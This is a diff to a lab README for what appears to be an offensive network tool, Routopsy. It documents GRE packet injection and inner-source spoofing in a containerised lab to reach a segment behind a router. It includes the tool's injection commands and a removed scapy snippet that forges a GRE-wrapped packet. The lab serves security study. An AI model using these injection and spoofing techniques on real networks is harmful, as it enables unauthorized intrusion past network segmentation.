@@ -64,33 +64,40 @@ endpoint. With zero knowledge you can omit it — Routopsy then probes the endpo
 IP itself — or point `--gre-inner-target` at a single internal IP. For a keyed
 endpoint (RFC 2890), pass `--gre-key` (Routopsy tries no-key first, then each key).
 
-## What it proves (and injection by hand)
+## Inject into the far network (`--gre-inject`)
 
 Because `r2` decapsulates from a non-peer source, the attacker can inject any inner
-packet into site B. The raw primitive, confirmed directly:
+packet into site B. With your own address as the inner source it round-trips — a
+live foothold you can confirm with `--gre-listen`:
+
+```bash
+sudo docker exec clab-routopsygre-attacker \
+  routopsy --gre-inject 172.31.31.2 --interface eth1 \
+           --gre-inner-target 10.20.20.11 --gre-count 3 --gre-listen 3
+# [+]Live foothold: 10.20.20.11 replied (3 reply/replies) -> 172.31.31.2
+#    decapsulates and routes your traffic inward.
+```
+
+With `--gre-spoof-src` you forge a **trusted internal** source — the packet appears
+inside site B to originate from a host the segment trusts (one-way; replies route
+to the forged address, not to you):
 
 ```bash
 # Watch inside site B:
 sudo docker exec clab-routopsygre-hostB tcpdump -ni eth1 icmp &
 
-# Attacker injects a GRE-wrapped echo for hostB (inner src spoofed):
-sudo docker exec clab-routopsygre-attacker python3 - <<'PY'
-from scapy.all import IP, GRE, ICMP, conf
-from scapy.all import L3RawSocket
-s = L3RawSocket(iface="eth1")
-s.send(IP(dst="172.31.31.2")/GRE()/IP(src="10.0.0.9", dst="10.20.20.11")/ICMP())
-PY
+sudo docker exec clab-routopsygre-attacker \
+  routopsy --gre-inject 172.31.31.2 --interface eth1 \
+           --gre-inner-target 10.20.20.11 --gre-spoof-src 10.0.0.9
 ```
 
-hostB — inside a VLAN/segment the attacker cannot route to — logs
+hostB — inside a segment the attacker cannot route to — logs
 `10.0.0.9 > 10.20.20.11: ICMP echo request`. Segmentation crossed with a crafted
-frame. The injected flow is one-way unless the inner source is reachable from the
-site (here `10.0.0.9` has no route back, so replies are dropped — pick a reachable
-inner source for a round trip, as `--gre-scan` does).
+frame, sourced from a spoofed internal address.
 
-This is the access primitive the GRE track builds on: next phases inject arbitrary
-inner traffic (`--gre-inject`) and bring up a kernel GRE netdev so routopsy's
-`--scan`/`--attack` engine peers OSPF/BGP over the tunnel (`--gre-connect`).
+This is the access primitive the rest of the GRE track builds on: the next phase
+brings up a kernel GRE netdev so routopsy's `--scan`/`--attack` engine peers
+OSPF/BGP over the tunnel (`--gre-connect`).
 
 ```bash
 ./destroy.sh
